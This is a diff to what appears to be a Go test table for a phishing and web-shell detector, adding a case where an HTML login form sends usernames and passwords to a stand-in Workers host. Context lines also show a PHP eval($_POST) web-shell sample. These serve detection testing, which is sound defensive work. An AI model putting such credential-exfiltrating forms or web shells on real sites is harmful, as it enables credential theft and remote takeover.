@@ -2662,6 +2662,16 @@ eval($_POST['c']);`,
 			wantYARAHit: true,
 		},
 		{
+			name:     "login form posting to a Workers address",
+			yamlRule: "phishing_workers_dev_exfil",
+			yaraRule: "phishing_credential_exfil",
+			ext:      ".html",
+			sample: `<form action="https://drop.example.workers.dev/c" method="post">
+<input type="text" name="u"><input type="password" name="p"></form>`,
+			wantYAMLHit: true,
+			wantYARAHit: true,
+		},
+		{
 			name:     "harvester mailing a hardcoded drop box",
 			yamlRule: "credential_mailer",
 			yaraRule: "credential_harvester_php",
